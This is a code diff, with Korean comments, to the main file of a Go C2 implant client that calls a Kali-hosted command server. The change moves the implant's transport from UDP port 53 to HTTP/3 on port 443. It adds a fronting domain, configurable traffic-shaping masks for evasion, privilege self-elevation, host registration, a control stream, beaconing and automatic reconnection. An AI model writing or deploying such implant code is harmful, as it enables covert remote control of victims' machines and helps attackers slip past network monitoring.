@@ -1,7 +1,9 @@
 package main
 
 import (
+	"context"
 	"encoding/base64"
+	"encoding/json"
 	"flag"
 	"log"
 	"net"
@@ -9,8 +11,6 @@ import (
 
 	"rhkwp/protocol"
 )
-
-const quicPort = 443
 
 // C2 주소: 빌드 시 -ldflags "-X main.defaultServer=<base64>" 로 주입 (기본 192.168.204.128)
 var defaultServer = "MTkyLjE2OC4yMDQuMTI4"
@@ -22,8 +22,24 @@ func serverAddr(v string) string {
 	return v
 }
 
+// maskFromJSON: DefaultMask() 위에 -mask JSON 오버레이를 덮는다.
+// 빠진 필드는 기본값을 유지하고, 잘못된 JSON은 fatal 플래그 오류로 처리한다.
+func maskFromJSON(js string) (protocol.Mask, error) {
+	m := protocol.DefaultMask()
+	if js == "" {
+		return m, nil
+	}
+	if err := json.Unmarshal([]byte(js), &m); err != nil {
+		return m, err
+	}
+	return m, nil
+}
+
 func main() {
 	remote := flag.String("server", serverAddr(defaultServer), "kali C2 주소")
+	front := flag.String("front", "", "프런트 도메인 (기본: 서버 IP 기반 sslip.io)")
+	var maskJSON string
+	flag.StringVar(&maskJSON, "mask", "", "셰이핑 파라미터 JSON 오버라이드 (선택)")
 	retried := flag.Bool("elevated", false, "내부용: 재실행 루프 방지")
 	flag.Parse()
 	if needsElevation(isElevated(), *retried) {
@@ -37,23 +53,52 @@ func main() {
 	if ip == nil {
 		log.Fatalf("bad server ip: %s", *remote)
 	}
-	uc, err := net.DialUDP("udp4", nil, &net.UDPAddr{IP: ip, Port: 53})
+	mask, err := maskFromJSON(maskJSON)
+	if err != nil {
+		log.Fatalf("bad -mask json: %v", err)
+	}
+	if *front == "" {
+		if *front = protocol.FrontForIP(ip); *front == "" {
+			log.Fatalf("프런트 도메인을 지정하세요: -front")
+		}
+	}
+	base, err := protocol.BaseKey()
 	if err != nil {
 		log.Fatal(err)
 	}
-	c := &client{conn: uc, host: ip, defrag: protocol.NewDefrag()}
+	ctx := context.Background()
+	cfg := protocol.H3Config{
+		Addr:  net.JoinHostPort(ip.String(), "443"),
+		Front: *front,
+		Mask:  mask,
+	}
+	c := &client{mask: mask}
 	for {
-		c.hello()
-		sid, _ := c.getSession()
-		log.Printf("session %04x established", sid)
+		h3, sid, ciph, err := protocol.Connect(ctx, cfg, base, hostname())
+		if err != nil {
+			log.Fatalf("register: %v", err)
+		}
+		ctl, err := h3.OpenBidi(ctx, "/v1/stream")
+		if err != nil {
+			_ = h3.Close()
+			log.Printf("control stream: %v", err)
+			time.Sleep(5 * time.Second)
+			continue
+		}
+		c.mu.Lock()
+		c.h3 = h3
+		c.ctl = ctl
+		c.sid = sid
+		c.cipher = ciph
+		c.mu.Unlock()
 		stop := make(chan struct{})
 		go c.beatLoop(stop)
-		err := c.loop()
+		log.Printf("session %04x established", sid)
+		err = c.loop()
 		close(stop)
+		_ = ctl.Close()
+		_ = h3.Close()
 		log.Printf("disconnected (%v), re-register in 5s", err)
-		c.mu.Lock()
-		c.defrag = protocol.NewDefrag()
-		c.mu.Unlock()
 		// ponytail: 5s 고정 재접속
 		time.Sleep(5 * time.Second)
 	}
